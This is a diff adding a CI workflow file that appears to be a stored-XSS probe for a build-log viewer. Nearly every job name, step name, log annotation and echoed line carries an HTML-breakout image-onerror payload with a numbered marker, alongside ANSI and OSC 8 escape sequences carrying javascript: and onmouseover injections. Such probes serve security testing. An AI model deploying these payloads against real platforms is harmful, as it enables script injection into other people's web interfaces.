@@ -1,0 +1,20 @@
+name: iCX9"><img src=x onerror=alert(1)>
+on: push
+jobs:
+  probe:
+    name: iCXA"><img src=x onerror=alert(2)>
+    runs-on: ubuntu-latest
+    steps:
+      - name: iCXB"><img src=x onerror=alert(3)>
+        run: |
+          echo 'iCXC"><img src=x onerror=alert(4)>'
+          printf '\033[31miCXD"><img src=x onerror=alert(5)>\033[0m\n'
+          printf '\033[1;38;5;196miCXE</span><img src=x onerror=alert(6)>\033[0m\n'
+          echo '::error title=iCXF"><img src=x onerror=alert(7)>::iCXG"><img src=x onerror=alert(8)>'
+          echo '::warning file=iCXH"><img src=x onerror=alert(9)>::iCXI"><img src=x onerror=alert(10)>'
+          echo '::notice::iCXJ"><img src=x onerror=alert(11)>'
+          echo '::group::iCXK"><img src=x onerror=alert(12)>'
+          echo inside
+          echo '::endgroup::'
+          printf 'iCXL\033]8;;javascript:alert(13)\033\\clickme\033]8;;\033\\\n'
+          printf 'iCXM\033]8;;https://example.com/"onmouseover="alert(14)\033\\hov\033]8;;\033\\\n'
